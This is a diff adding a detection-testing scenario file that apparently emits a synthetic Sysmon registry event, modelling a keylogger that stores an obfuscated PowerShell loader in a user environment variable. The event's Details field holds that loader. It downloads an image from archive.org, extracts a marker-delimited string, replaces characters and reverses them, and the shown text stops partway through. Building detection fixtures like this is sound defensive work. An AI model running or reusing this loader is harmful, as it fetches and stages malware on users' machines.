@@ -1,0 +1,170 @@
+type: scenario
+description: |
+  A script host stores a long obfuscated script in a user environment
+  variable. Sysmon EID 13 (RegistryEvent value-set) records a process, for
+  example C:\Windows\System32\WScript.exe, setting a string value, for example
+  INTERNAL_DB_CACHE, under the user's HKU\<SID>\Environment key to a block of
+  obfuscated PowerShell script text of nearly 20,000 characters. Values under
+  this key are the user's environment variables, which Windows passes to
+  processes started in the user's later sessions. The event is evidence of
+  the value write, not of any process later reading or running the text.
+tags: [eid13, vip-keylogger]
+mitre:
+  tactics: [defense-evasion]
+  techniques: [T1112, T1027.011]
+
+state:
+  host_short:       gen.hostname(class=windows-workstation)
+  host_short_upper: fn.upper(ref.host_short)
+  computer:         ref.host_short_upper
+  sysmon_pid:       gen.int(min=1000, max=4000)
+  sysmon_tid:       gen.int(min=1000, max=9999)
+  process_pid:      gen.int(min=4001, max=9999)
+  process_guid_raw: gen.uuid()
+  process_guid:     "{${ref.process_guid_raw}}"
+  event_record_id:  gen.int(min=5000, max=999999)
+  user_name:        gen.username()
+  user:             "${ref.host_short_upper}\\${ref.user_name}"
+  user_rid:         gen.int(min=1001, max=1999)
+  user_sid:         "S-1-5-21-111222333-444555666-777888999-${ref.user_rid}"
+  image:            "C:\\Windows\\System32\\WScript.exe"
+  value_name:       INTERNAL_DB_CACHE
+
+steps:
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Sysmon
+            "@Guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"
+          EventID: 13
+          Version: 2
+          Level: 4
+          Task: 13
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.event_record_id
+          Correlation: {}
+          Execution:
+            "@ProcessID": ref.sysmon_pid
+            "@ThreadID": ref.sysmon_tid
+          Channel: Microsoft-Windows-Sysmon/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": RuleName
+              "#text": "-"
+            - "@Name": EventType
+              "#text": SetValue
+            - "@Name": UtcTime
+              "#text": gen.timestamp(format=sysmon)
+            - "@Name": ProcessGuid
+              "#text": ref.process_guid
+            - "@Name": ProcessId
+              "#text": ref.process_pid
+            - "@Name": Image
+              "#text": ref.image
+            - "@Name": TargetObject
+              "#text": "HKU\\${ref.user_sid}\\Environment\\${ref.value_name}"
+            - "@Name": Details
+              "#text": "$SB8J87ohSJbALsQPaeEZe7xzV2eFRdEwN5QknhRb4IadwXtlNhzeUSRAWyM3y8SRNJk0M1zqgTd75GP8s0MiCtzyy8zXLq8Pgbg3TheX9zOmFyB6qD8zcdSCAQV7lsT3nY1eGWzbqOydIFzBgBrVYg7gY8pKnvN1TQoZOG8TUUOhaWjbNtyp9rhXx2J8delEZ0FIQBfsKMzrSdF5kq7yCzF4bieMDXZgsZ0vZIiTAK27cl1bwlBjZcO3RFJbD4VjIeBF44VZueEyMdEykXPVJgN4Ta1q0LjwS7ePwHjgo8dyYFe2jtvhY9G2z0ZIaXh7Q6mKWn0YPtG0wUfhcXvc4WWVy3qpsUP6nTY55dCPGaEfbmnrFXEIHjACdgYsmTiAsfVKrgsDZClvjv53kbeqJd4FSgGaerSnK4ZQ807mS1oqx5RQi8uOVyqW1fz3zG4ETvY5sFSPW0BnvKrOXaaH0mWPQMErFZ4gLAvuN0QpwI42EdEWFm6GE3MepSg54EFtg2PQMDqhFp3DbfFvWbnH0Hs4VhCLCErIloCfzMpVpDbGAcwfJ4tGtF0Ew5hQNj7f1UGh8Ox3iYhB9fuNhaSTimq4PDprFGdaQXrfCsjPgNMDSo20lVY6hOaLM98IjaLbdO9rONZwmVzUN1RN2AEjL0jYuatxHpMEugsFmkH6F0Iy0hQRFR9TpZSppCB9p0p9COVHG44hyJVwNxVHD5yPPOaIpNmeSSy6UQpiwFdFCxMZOq9MFWXGWSkTRmZ9TrALeiFH6Q1bYXTqNeGDxk560HhyNPpGeXapvfVjobaMDpWcuiTVPsS9PL8vrv='https://archive.org/download/marchwinrump1/marchwinrump1.png';\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $7jLeKxTo5DbUkahg85rORXS8JcdBXNOE5OwJUCXmpBBMmjg5dpDBAmHremxDf0xV5VDZL4MfSRTVUbjjNPyn6KDZJ5a1NVvdtb2m6hdolAd2WkKQDDL3FbstvXzliune6GjRq246vhw4D9r2LrjgGYuEcr2qq9IfcIfL38UQCnRKr4iqwalS0HQ0DyBGmSftnSnmWBJKcDrzXyW6afEEtCL2vGOa53fieEFNlFChDx31iKeOqcelAeJA4cpifeak3fgU9QvCdHXfpcYmYiOgD31QrIquEgT552QKBSaJVRh9I5TDgIIKvksncW2086k65ezthG7EKkU2omwWxmj6mYQpsET4cGXXp5TxZydVVZs2Ygnm0yH6iV9xtgqgDbiuN8l9a1wBV0SMP3u0RCP4WnZDRV5f50QrZSivtoAmpTIpnlb8bvVCWqtm4SMOXIyZ4wlHz3mSPCegOJXJypDuEMVZhcHVDlFXoP2hJrvjChLzF7Wt84eWnwEPir5abuMjpqAxpJZUNHR3SZEW9CFqqc0tk8x4atI1GvCDIOJlp5vTS1Po5oT4k3IOgOHLfSxci4hpexTrTsxg15tcIYoLzKZg2biDzZgJ20Zowb3RYuStE7qUDDxSVCIFKghHGZBoaHhaBZr6Wmdw6kD108ipTCOCwDj4Q9V1VPVVHM5ReujdZbSI9HrZhdmXeLconbn4qcvhig2dMVWYqZuokXWlgL1eX2QMGszSp510LyJzSJBWMyuGRTfE6cdYdluKhwZxroRrJS31KDIxFDybHIV2HNBkkPx5ninMhTg4OqIFsN3Wn0AhkKrH1XqVogQo8hmGXHGKFcy7NVcrtniyyFsTqi6Cul7rQdtKfvK2qPVQnPd4dM4576rsR=New-Object Net.WebClient;\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $WtJYweouHil0KKwT6IAua2aULwpMaPAnzNPuJfk7EHJpiB3pwzhXhuOZ4p7tWsZl0BF8FzYE9l9RvqkG81MsX1DCOqIaD1DblrEgnvkunLTRaFz32Xgw7lVtcSvTmtfch2XNaTda5yOD8jjS444RhxvVKFC3zh1tTZTAgXiPBjjrKt7k667rtalbveVKUr0O7Xw5vw33zTn47ddQRgWqcWKIcuovTIFnXxX9dDXj97fQWoBciMmZBbNmmZKxIxR22UGkGDVgYZZ33OO8rTOexi4bYxKvcaoSdTFQqjWabtWY0ncilJrUWVfcBPG3hUexg7zNZLQymzMKL81KT9jZLOlh7bQLRDjIZ29YMYgKIrAL8CRfHZrxa0ltYSACeNEwdDlws0OH7TmnPWXSuHJ4tBUso4hlrlIEiRUCeB0vqoltWNdGBxxF2Peum1FvhJwv7GvE3qfIAWcPQQME152GP0h8qqLraVym13Aii4uAuqQWLehkkOtssspadeBlYU0ts0TlHzDdb0LMGJevIxrXTP5cDbboeM0tLBskmmkDk4J23JQppGu3mTuQ=$7jLeKxTo5DbUkahg85rORXS8JcdBXNOE5OwJUCXmpBBMmjg5dpDBAmHremxDf0xV5VDZL4MfSRTVUbjjNPyn6KDZJ5a1NVvdtb2m6hdolAd2WkKQDDL3FbstvXzliune6GjRq246vhw4D9r2LrjgGYuEcr2qq9IfcIfL38UQCnRKr4iqwalS0HQ0DyBGmSftnSnmWBJKcDrzXyW6afEEtCL2vGOa53fieEFNlFChDx31iKeOqcelAeJA4cpifeak3fgU9QvCdHXfpcYmYiOgD31QrIquEgT552QKBSaJVRh9I5TDgIIKvksncW2086k65ezthG7EKkU2omwWxmj6mYQpsET4cGXXp5TxZydVVZs2Ygnm0yH6iV9xtgqgDbiuN8l9a1wBV0SMP3u0RCP4WnZDRV5f50QrZSivtoAmpTIpnlb8bvVCWqtm4SMOXIyZ4wlHz3mSPCegOJXJypDuEMVZhcHVDlFXoP2hJrvjChLzF7Wt84eWnwEPir5abuMjpqAxpJZUNHR3SZEW9CFqqc0tk8x4atI1GvCDIOJlp5vTS1Po5oT4k3IOgOHLfSxci4hpexTrTsxg15tcIYoLzKZg2biDzZgJ20Zowb3RYuStE7qUDDxSVCIFKghHGZBoaHhaBZr6Wmdw6kD108ipTCOCwDj4Q9V1VPVVHM5ReujdZbSI9HrZhdmXeLconbn4qcvhig2dMVWYqZuokXWlgL1eX2QMGszSp510LyJzSJBWMyuGRTfE6cdYdluKhwZxroRrJS31KDIxFDybHIV2HNBkkPx5ninMhTg4OqIFsN3Wn0AhkKrH1XqVogQo8hmGXHGKFcy7NVcrtniyyFsTqi6Cul7rQdtKfvK2qPVQnPd4dM4576rsR.DownloadData($SB8J87ohSJbALsQPaeEZe7xzV2eFRdEwN5QknhRb4IadwXtlNhzeUSRAWyM3y8SRNJk0M1zqgTd75GP8s0MiCtzyy8zXLq8Pgbg3TheX9zOmFyB6qD8zcdSCAQV7lsT3nY1eGWzbqOydIFzBgBrVYg7gY8pKnvN1TQoZOG8TUUOhaWjbNtyp9rhXx2J8delEZ0FIQBfsKMzrSdF5kq7yCzF4bieMDXZgsZ0vZIiTAK27cl1bwlBjZcO3RFJbD4VjIeBF44VZueEyMdEykXPVJgN4Ta1q0LjwS7ePwHjgo8dyYFe2jtvhY9G2z0ZIaXh7Q6mKWn0YPtG0wUfhcXvc4WWVy3qpsUP6nTY55dCPGaEfbmnrFXEIHjACdgYsmTiAsfVKrgsDZClvjv53kbeqJd4FSgGaerSnK4ZQ807mS1oqx5RQi8uOVyqW1fz3zG4ETvY5sFSPW0BnvKrOXaaH0mWPQMErFZ4gLAvuN0QpwI42EdEWFm6GE3MepSg54EFtg2PQMDqhFp3DbfFvWbnH0Hs4VhCLCErIloCfzMpVpDbGAcwfJ4tGtF0Ew5hQNj7f1UGh8Ox3iYhB9fuNhaSTimq4PDprFGdaQXrfCsjPgNMDSo20lVY6hOaLM98IjaLbdO9rONZwmVzUN1RN2AEjL0jYuatxHpMEugsFmkH6F0Iy0hQRFR9TpZSppCB9p0p9COVHG44hyJVwNxVHD5yPPOaIpNmeSSy6UQpiwFdFCxMZOq9MFWXGWSkTRmZ9TrALeiFH6Q1bYXTqNeGDxk560HhyNPpGeXapvfVjobaMDpWcuiTVPsS9PL8vrv);\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $ebIIkkEofZ4308KmTxnygjXPGKZVrac5bJWieu1EYsWOcMEmmTJwhSkHEM=[tExt.EnCODING]::UTF8.GetString($WtJYweouHil0KKwT6IAua2aULwpMaPAnzNPuJfk7EHJpiB3pwzhXhuOZ4p7tWsZl0BF8FzYE9l9RvqkG81MsX1DCOqIaD1DblrEgnvkunLTRaFz32Xgw7lVtcSvTmtfch2XNaTda5yOD8jjS444RhxvVKFC3zh1tTZTAgXiPBjjrKt7k667rtalbveVKUr0O7Xw5vw33zTn47ddQRgWqcWKIcuovTIFnXxX9dDXj97fQWoBciMmZBbNmmZKxIxR22UGkGDVgYZZ33OO8rTOexi4bYxKvcaoSdTFQqjWabtWY0ncilJrUWVfcBPG3hUexg7zNZLQymzMKL81KT9jZLOlh7bQLRDjIZ29YMYgKIrAL8CRfHZrxa0ltYSACeNEwdDlws0OH7TmnPWXSuHJ4tBUso4hlrlIEiRUCeB0vqoltWNdGBxxF2Peum1FvhJwv7GvE3qfIAWcPQQME152GP0h8qqLraVym13Aii4uAuqQWLehkkOtssspadeBlYU0ts0TlHzDdb0LMGJevIxrXTP5cDbboeM0tLBskmmkDk4J23JQppGu3mTuQ);\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $zH0IykpHG9NBXEFq3Wq0RtecQmhtEGmYGpYJn25syJiuYavzvEHzqzOA8mvCdlkXyE6lhZCkm4ugV1jmSSWelpdMxcRXjHNm1yDsAcGa78zEXkjnNOCawxLPmoJZJ4b0BXXAdHGtXzM4C0R63xNP7SVXGm6wW9mzB4TlYiCnRQL70WaqKqP4e1qBUk0d3pVjeewgOfPmXUTrFldz4GwOuOtgNlqddkBR3xaWiZnSo5K1B73gTiiciUKjv8LWRnziXFnEtozB2c6LRUpsTbsrJ12IIktSP2eu55id5KyU1PeqLglblnoLxxcHIVmIBzT7XPsUTGvZTDNjxSOQsdSVv11jDzsBhGu87uqQvVwyK68qGLn81UdKh3QdFEWOY3X9IT6WyI9YB2H3YRNE4uwTPOMdix7CFhlzNPPR9BDJBn9sejvBQp9W7xVS21EcQbwPDHHmKnmhA1tkhE8jEzZUnFcxKUSCQ0npNs53hNP3wvUDKmob3rKk7yNcAFaoykiwFTuFiRk1zkpSldyebEPEG3BKAp9L1gytV6qD6OUYLOcmPKdTbLv7cHbkrFTDa9txkETdB0fvdCbKVdOthyrLnGFAA0418drLkUMEhBGcCwoWudt06SEGJI06AQCNAn4n='IN-';\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $TEmci46Iz4ZFIO4BvqZhSnu3a7OutoNyiZ3rQrCMfvVsxVjtLfTeRup7Hu8ZAeAr6fJwsZ0VF0yFFrPXxit3WL0zOUJsLUCMxILpqcPUf0bJdX6PRutW61VLmEZXoXPq82MNbrlsgC1q0NLP3h35b0XdsCtUobDR0dSOP8HipldqqqNP5BwlTvGLPRXEyyykpGzFUbKpm8mUah9dhJhAymxJh4LEPrmi2v0SNCKTc40SLsCIbay0XjIHwpjgIpsQDjLgcHyunpp0HySUMpW6RBAkRd24zUd9STM2ZWwigOS5HfD6BQxPB0aoTVobJDw1Ss127RyXIqsjXQmULna5O6H7jH4nPtAG1czggz1d1hfyncHlF2hI0U2lYhPoIp0kLzFtQYXO1pQ4LWSkGTRzjXYxUscjcGpIICvJzsv3bAVktPkHCVl6sMSxmk2GhZBOZpTWULYCcS20iYpbOGsceSvpRAVs9ZcmMK8JCgc1w7t0ln8pFdrjBxJTB9tc0PpQtaNl3NjWfQnYgKWGyMNoGF8IiHyTfmq2HqSoIX282QtO1uA3S1piNJPOX4AZDXDX3nteItN0i6Wnp5N4ZiPU0Mva6FXZ8jkcVJw2DOF2J6v08VbJYQ='-in1';\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $XT8X5pApCE7IxqcNNEkROm3paFqhZPZIzDq3TNEMWS8LTEROhYsVN7iMaFiPWMXJC55rhixFDuafYwxU1Ty7Cbp6KEXMrqmIaGKHdLh51llFezRPzRwP3OmUcdggLxSDt5pHu7A9uwgojGrBQoJS6PxEGtdZqS3H865iDch7vi529fqCHKpeU8RIobuNlbXfEpzz1wZGz6l7Z3bEiD4Pdk3vZLhAaqwdrDssud=$ebIIkkEofZ4308KmTxnygjXPGKZVrac5bJWieu1EYsWOcMEmmTJwhSkHEM.IndexOf($zH0IykpHG9NBXEFq3Wq0RtecQmhtEGmYGpYJn25syJiuYavzvEHzqzOA8mvCdlkXyE6lhZCkm4ugV1jmSSWelpdMxcRXjHNm1yDsAcGa78zEXkjnNOCawxLPmoJZJ4b0BXXAdHGtXzM4C0R63xNP7SVXGm6wW9mzB4TlYiCnRQL70WaqKqP4e1qBUk0d3pVjeewgOfPmXUTrFldz4GwOuOtgNlqddkBR3xaWiZnSo5K1B73gTiiciUKjv8LWRnziXFnEtozB2c6LRUpsTbsrJ12IIktSP2eu55id5KyU1PeqLglblnoLxxcHIVmIBzT7XPsUTGvZTDNjxSOQsdSVv11jDzsBhGu87uqQvVwyK68qGLn81UdKh3QdFEWOY3X9IT6WyI9YB2H3YRNE4uwTPOMdix7CFhlzNPPR9BDJBn9sejvBQp9W7xVS21EcQbwPDHHmKnmhA1tkhE8jEzZUnFcxKUSCQ0npNs53hNP3wvUDKmob3rKk7yNcAFaoykiwFTuFiRk1zkpSldyebEPEG3BKAp9L1gytV6qD6OUYLOcmPKdTbLv7cHbkrFTDa9txkETdB0fvdCbKVdOthyrLnGFAA0418drLkUMEhBGcCwoWudt06SEGJI06AQCNAn4n);\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $dGdkKeYqPYkwvvDe8yo13HiDimaIGsnLHOHpInpIBscY4RDc0hLLBKoaX9dVvj4EbSav3NepFkoEGkCSfAWrlqqrWxHi0fZT41UBEDo3U5UAMNpXNiCTFX86QIgbw5gvvymmMIEnR5WUBU0rJrLCISJxUVaqFYEQ3H2c6oXzcWbr1xvmG9DERaVTZSIKXLo9N4FbaXBkQiM0G5Ua521uZgyjHpvvy0KaqZ4lEi4FaIqj1hTZIKXOmyQT1xZvRLbQNlq8sVPcLN3ldT6bVTGADVvSD7NMtIeMViSO15UhyhyN4jKf564naoDn9Y2oEj2bz4NCHbqUyVvWfaC8tdxltoE5IVLHYYF2ADKv4FRyegX6LALiKmrqAKxTIt1K5qHdDchlnQ1SV9XIQIAnfivL9RAyqs7yfhyLj8m4V9kDV68U0dPeaiyBjRF6MG6nu3K8SdCSQYLXLCkDjBGeuE2J0t3xeqp8flmV5jocJO7PWmnVgaVDSzx0klWsKcXs32JlA4O78q6AEai8BH8YzFdclyDguEazdp28GJOjKQjOV12b6se7RgdvYRkJuho28m14XRBxOZTrzViSGo5kPRd2yl0dCevz0EBP4lbs9Kt5TpDFs6AcWe2S4oy50NXFm56rHOwaYZlPWpTeXJLo1ctiCNZuR9PeZf5qtZPdn1TVDJKeLthdx75Hy=$ebIIkkEofZ4308KmTxnygjXPGKZVrac5bJWieu1EYsWOcMEmmTJwhSkHEM.LastIndexOf($TEmci46Iz4ZFIO4BvqZhSnu3a7OutoNyiZ3rQrCMfvVsxVjtLfTeRup7Hu8ZAeAr6fJwsZ0VF0yFFrPXxit3WL0zOUJsLUCMxILpqcPUf0bJdX6PRutW61VLmEZXoXPq82MNbrlsgC1q0NLP3h35b0XdsCtUobDR0dSOP8HipldqqqNP5BwlTvGLPRXEyyykpGzFUbKpm8mUah9dhJhAymxJh4LEPrmi2v0SNCKTc40SLsCIbay0XjIHwpjgIpsQDjLgcHyunpp0HySUMpW6RBAkRd24zUd9STM2ZWwigOS5HfD6BQxPB0aoTVobJDw1Ss127RyXIqsjXQmULna5O6H7jH4nPtAG1czggz1d1hfyncHlF2hI0U2lYhPoIp0kLzFtQYXO1pQ4LWSkGTRzjXYxUscjcGpIICvJzsv3bAVktPkHCVl6sMSxmk2GhZBOZpTWULYCcS20iYpbOGsceSvpRAVs9ZcmMK8JCgc1w7t0ln8pFdrjBxJTB9tc0PpQtaNl3NjWfQnYgKWGyMNoGF8IiHyTfmq2HqSoIX282QtO1uA3S1piNJPOX4AZDXDX3nteItN0i6Wnp5N4ZiPU0Mva6FXZ8jkcVJw2DOF2J6v08VbJYQ);\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                if($XT8X5pApCE7IxqcNNEkROm3paFqhZPZIzDq3TNEMWS8LTEROhYsVN7iMaFiPWMXJC55rhixFDuafYwxU1Ty7Cbp6KEXMrqmIaGKHdLh51llFezRPzRwP3OmUcdggLxSDt5pHu7A9uwgojGrBQoJS6PxEGtdZqS3H865iDch7vi529fqCHKpeU8RIobuNlbXfEpzz1wZGz6l7Z3bEiD4Pdk3vZLhAaqwdrDssud -eq -1 -or $dGdkKeYqPYkwvvDe8yo13HiDimaIGsnLHOHpInpIBscY4RDc0hLLBKoaX9dVvj4EbSav3NepFkoEGkCSfAWrlqqrWxHi0fZT41UBEDo3U5UAMNpXNiCTFX86QIgbw5gvvymmMIEnR5WUBU0rJrLCISJxUVaqFYEQ3H2c6oXzcWbr1xvmG9DERaVTZSIKXLo9N4FbaXBkQiM0G5Ua521uZgyjHpvvy0KaqZ4lEi4FaIqj1hTZIKXOmyQT1xZvRLbQNlq8sVPcLN3ldT6bVTGADVvSD7NMtIeMViSO15UhyhyN4jKf564naoDn9Y2oEj2bz4NCHbqUyVvWfaC8tdxltoE5IVLHYYF2ADKv4FRyegX6LALiKmrqAKxTIt1K5qHdDchlnQ1SV9XIQIAnfivL9RAyqs7yfhyLj8m4V9kDV68U0dPeaiyBjRF6MG6nu3K8SdCSQYLXLCkDjBGeuE2J0t3xeqp8flmV5jocJO7PWmnVgaVDSzx0klWsKcXs32JlA4O78q6AEai8BH8YzFdclyDguEazdp28GJOjKQjOV12b6se7RgdvYRkJuho28m14XRBxOZTrzViSGo5kPRd2yl0dCevz0EBP4lbs9Kt5TpDFs6AcWe2S4oy50NXFm56rHOwaYZlPWpTeXJLo1ctiCNZuR9PeZf5qtZPdn1TVDJKeLthdx75Hy -eq -1){\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                return}\r\n\
+                \r\n\
+                ;\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $lKkSukxlK5fbV3Mb2KVbxuKOYS45VXKt2HcJbSj6agSbKhDX20z6Rbak1Wo3DzfOib0VF2uCvtML3Jac1mVmuhCgU3X18YzMCR94ppf6gYM0ouqwPsXDLAnNkzJd=$XT8X5pApCE7IxqcNNEkROm3paFqhZPZIzDq3TNEMWS8LTEROhYsVN7iMaFiPWMXJC55rhixFDuafYwxU1Ty7Cbp6KEXMrqmIaGKHdLh51llFezRPzRwP3OmUcdggLxSDt5pHu7A9uwgojGrBQoJS6PxEGtdZqS3H865iDch7vi529fqCHKpeU8RIobuNlbXfEpzz1wZGz6l7Z3bEiD4Pdk3vZLhAaqwdrDssud+$zH0IykpHG9NBXEFq3Wq0RtecQmhtEGmYGpYJn25syJiuYavzvEHzqzOA8mvCdlkXyE6lhZCkm4ugV1jmSSWelpdMxcRXjHNm1yDsAcGa78zEXkjnNOCawxLPmoJZJ4b0BXXAdHGtXzM4C0R63xNP7SVXGm6wW9mzB4TlYiCnRQL70WaqKqP4e1qBUk0d3pVjeewgOfPmXUTrFldz4GwOuOtgNlqddkBR3xaWiZnSo5K1B73gTiiciUKjv8LWRnziXFnEtozB2c6LRUpsTbsrJ12IIktSP2eu55id5KyU1PeqLglblnoLxxcHIVmIBzT7XPsUTGvZTDNjxSOQsdSVv11jDzsBhGu87uqQvVwyK68qGLn81UdKh3QdFEWOY3X9IT6WyI9YB2H3YRNE4uwTPOMdix7CFhlzNPPR9BDJBn9sejvBQp9W7xVS21EcQbwPDHHmKnmhA1tkhE8jEzZUnFcxKUSCQ0npNs53hNP3wvUDKmob3rKk7yNcAFaoykiwFTuFiRk1zkpSldyebEPEG3BKAp9L1gytV6qD6OUYLOcmPKdTbLv7cHbkrFTDa9txkETdB0fvdCbKVdOthyrLnGFAA0418drLkUMEhBGcCwoWudt06SEGJI06AQCNAn4n.Length;\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $ONpwANZSldxbtMMPKGsYg5Zvd0Vxco9id6Own4O0j25m8VIx3wm6TIOnWYwQdxUIQw74pgDpnFJQ6EuLS9ijmtq1oRaJvmfJMm4DAjqYrJ2ioQQ5hXJ9mcVilF36iP1eruwzP1cwtV5WzWyqSpNyRopjbrHe82SzLprM0kWt9omlQAGnAYX6XQjAkAMzDDEd3eunMY41kTKLLZlNPHzEi0EvMzgXM3kX014a1015MdtK7imuaOCfHCewHAYRMdJ53BFysl0p5VQ5A8zE9K2kvh2dIEdBVXUAjUrhGsvGFZVutjWzMn3mQ84DZ1AthB4joiCI1oAVqbbyZ5jqmAeMNqGfBJ51GEpvMfz3oIhGsVg5e71fhtLkH4bm3K7fhZDdKwkofxNnhnlQtunGAJwI7AOgqOhHPpkUn24l25m6v0KgTVLF7b8Ep7659BOyjkaymEDUG7zuFxJ64QMQZQmV54Z4LCCinVlFAS8PeOSUE8H1k5H97fivXoZ1CzmeTd2uq1Dl6hTVuT8dK0fMPUUUV6K8pRYoYsPFTsNlraV59aAh86ippxt6RuAftcueW5LAbOUQrxvj196Ue2zP8TyIhWlDjU5jS62k1azHzrBbKp=$ebIIkkEofZ4308KmTxnygjXPGKZVrac5bJWieu1EYsWOcMEmmTJwhSkHEM.Substring($lKkSukxlK5fbV3Mb2KVbxuKOYS45VXKt2HcJbSj6agSbKhDX20z6Rbak1Wo3DzfOib0VF2uCvtML3Jac1mVmuhCgU3X18YzMCR94ppf6gYM0ouqwPsXDLAnNkzJd,$dGdkKeYqPYkwvvDe8yo13HiDimaIGsnLHOHpInpIBscY4RDc0hLLBKoaX9dVvj4EbSav3NepFkoEGkCSfAWrlqqrWxHi0fZT41UBEDo3U5UAMNpXNiCTFX86QIgbw5gvvymmMIEnR5WUBU0rJrLCISJxUVaqFYEQ3H2c6oXzcWbr1xvmG9DERaVTZSIKXLo9N4FbaXBkQiM0G5Ua521uZgyjHpvvy0KaqZ4lEi4FaIqj1hTZIKXOmyQT1xZvRLbQNlq8sVPcLN3ldT6bVTGADVvSD7NMtIeMViSO15UhyhyN4jKf564naoDn9Y2oEj2bz4NCHbqUyVvWfaC8tdxltoE5IVLHYYF2ADKv4FRyegX6LALiKmrqAKxTIt1K5qHdDchlnQ1SV9XIQIAnfivL9RAyqs7yfhyLj8m4V9kDV68U0dPeaiyBjRF6MG6nu3K8SdCSQYLXLCkDjBGeuE2J0t3xeqp8flmV5jocJO7PWmnVgaVDSzx0klWsKcXs32JlA4O78q6AEai8BH8YzFdclyDguEazdp28GJOjKQjOV12b6se7RgdvYRkJuho28m14XRBxOZTrzViSGo5kPRd2yl0dCevz0EBP4lbs9Kt5TpDFs6AcWe2S4oy50NXFm56rHOwaYZlPWpTeXJLo1ctiCNZuR9PeZf5qtZPdn1TVDJKeLthdx75Hy-$lKkSukxlK5fbV3Mb2KVbxuKOYS45VXKt2HcJbSj6agSbKhDX20z6Rbak1Wo3DzfOib0VF2uCvtML3Jac1mVmuhCgU3X18YzMCR94ppf6gYM0ouqwPsXDLAnNkzJd);\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $xLVk03O64dzZBOhe9t6HJoJQZ7le6SwoJ5NzXCkEx5lZYHzUGUKEYrcLkT2SCTZruSzwblhjixm7MNxqSjpVPiqRJRkIETKDUIGFg23JpSsYlFHs36VASzu07JQYekGiOM9mOdoJ24kmD3dKJrJltnRB6WanhxndhU7EnrJd7KwN52KhoA0ESmMvMST4oR06hDXVygp2m8ajlhuxFpCRT4iBqfNix3hs073w7vM5Kr3Tcin9D01kJlubZpqygm6dau3RuJSLchETk5DYlpnz4rlXBxq6FxkbXN6EW9X72QmUmf1LC3xTlZmzskXEmudydeC2bEQdOFsHnPHTL9Lk0wXMQhLxKsWrs0NALqkR5iuYh0aJRwWDXsFXxMtzEjffoQDGXHKyszhbgFmHkSlEwE=$ONpwANZSldxbtMMPKGsYg5Zvd0Vxco9id6Own4O0j25m8VIx3wm6TIOnWYwQdxUIQw74pgDpnFJQ6EuLS9ijmtq1oRaJvmfJMm4DAjqYrJ2ioQQ5hXJ9mcVilF36iP1eruwzP1cwtV5WzWyqSpNyRopjbrHe82SzLprM0kWt9omlQAGnAYX6XQjAkAMzDDEd3eunMY41kTKLLZlNPHzEi0EvMzgXM3kX014a1015MdtK7imuaOCfHCewHAYRMdJ53BFysl0p5VQ5A8zE9K2kvh2dIEdBVXUAjUrhGsvGFZVutjWzMn3mQ84DZ1AthB4joiCI1oAVqbbyZ5jqmAeMNqGfBJ51GEpvMfz3oIhGsVg5e71fhtLkH4bm3K7fhZDdKwkofxNnhnlQtunGAJwI7AOgqOhHPpkUn24l25m6v0KgTVLF7b8Ep7659BOyjkaymEDUG7zuFxJ64QMQZQmV54Z4LCCinVlFAS8PeOSUE8H1k5H97fivXoZ1CzmeTd2uq1Dl6hTVuT8dK0fMPUUUV6K8pRYoYsPFTsNlraV59aAh86ippxt6RuAftcueW5LAbOUQrxvj196Ue2zP8TyIhWlDjU5jS62k1azHzrBbKp.Replace('#','A').ToCharArray();\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                [Array]::Reverse($xLVk03O64dzZBOhe9t6HJoJQZ7le6SwoJ5NzXCkEx5lZYHzUGUKEYrcLkT2SCTZruSzwblhjixm7MNxqSjpVPiqRJRkIETKDUIGFg23JpSsYlFHs36VASzu07JQYekGiOM9mOdoJ24kmD3dKJrJltnRB6WanhxndhU7EnrJd7KwN52KhoA0ESmMvMST4oR06hDXVygp2m8ajlhuxFpCRT4iBqfNix3hs073w7vM5Kr3Tcin9D01kJlubZpqygm6dau3RuJSLchETk5DYlpnz4rlXBxq6FxkbXN6EW9X72QmUmf1LC3xTlZmzskXEmudydeC2bEQdOFsHnPHTL9Lk0wXMQhLxKsWrs0NALqkR5iuYh0aJRwWDXsFXxMtzEjffoQDGXHKyszhbgFmHkSlEwE);\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $YdblIaNYhlH955Dnhex6CuGIFaBrh1h4Yk4YU9XLN9CRfPdg8TnO2NufT7de2KdjcwQ59drVJv4oS72tSgay2MpTISbJnOLfKAwZTFS4X0Pxm2Umqn4CPIjItc53dKwIH3PJvWD6V4zg1ai357h6cYxXeGPlxHpMAzI5LIy5suVWB7UjrEfaMPEtXq9QIUlJSgYNfg9PPNAe5EKhBczDBcbC8gSjLSa8vdGdUnGj8tKMxT1rrF21xWWbFytp7z6Ir2J62BAFmYwf7nVKdymNYoCBvidm7KYxRhR04khwgq2u3Vnrwx3LUnthO0zsL8de4bLT6jrl9X3Hpp3NSpjzxPcAiQmQdeaKSnb0FCpl8Frx5wN6z5rsjiJnZPTu3LV3o90Nl2dyR6VjjlIn6XNiJ1NJEmuz67dgjhBXW4EbIkF7chntTDgzBGSveVuTVNWKWRWioxwmIiz2LrsK0GIoKyrfyLYnzbtLz2FAqnCadf3S4QJzVxs3zRafYPfqKZT0WQOayLoTMIFxL6UOm5i7Y2uN0OWBzQJXVa3QcFw=$xLVk03O64dzZBOhe9t6HJoJQZ7le6SwoJ5NzXCkEx5lZYHzUGUKEYrcLkT2SCTZruSzwblhjixm7MNxqSjpVPiqRJRkIETKDUIGFg23JpSsYlFHs36VASzu07JQYekGiOM9mOdoJ24kmD3dKJrJltnRB6WanhxndhU7EnrJd7KwN52KhoA0ESmMvMST4oR06hDXVygp2m8ajl